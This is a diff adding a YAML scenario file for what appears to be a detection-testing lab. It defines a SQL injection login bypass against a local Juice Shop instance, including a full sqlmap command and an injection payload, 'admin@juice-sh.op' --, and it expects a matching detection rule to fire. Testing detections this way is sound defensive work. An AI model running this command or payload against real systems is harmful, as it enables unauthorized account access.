@@ -1,0 +1,21 @@
+scenario_id: WEB-001
+name: "SQLi Login Bypass - Juice Shop"
+domain: web
+mitre:
+  tactic: "Initial Access"
+  technique: "T1190"
+attack:
+  type: sqli
+  tool: "sqlmap"
+  command: >
+    sqlmap -u "http://localhost:3000/rest/user/login"
+    --data='{"email":"*","password":"a"}' --headers="Content-Type: application/json"
+    --batch --level=5 --risk=3 --technique=B --ignore-code=401 --string="authentication"
+    --flush-session
+  payload_note: "email=admin@juice-sh.op' --"
+detection:
+  expect_rule_id: "100101"
+  expect_log_source: "lab/juiceshop_access.log"
+  timeout_seconds: 120
+output:
+  ticket_dir: "reports/generated"
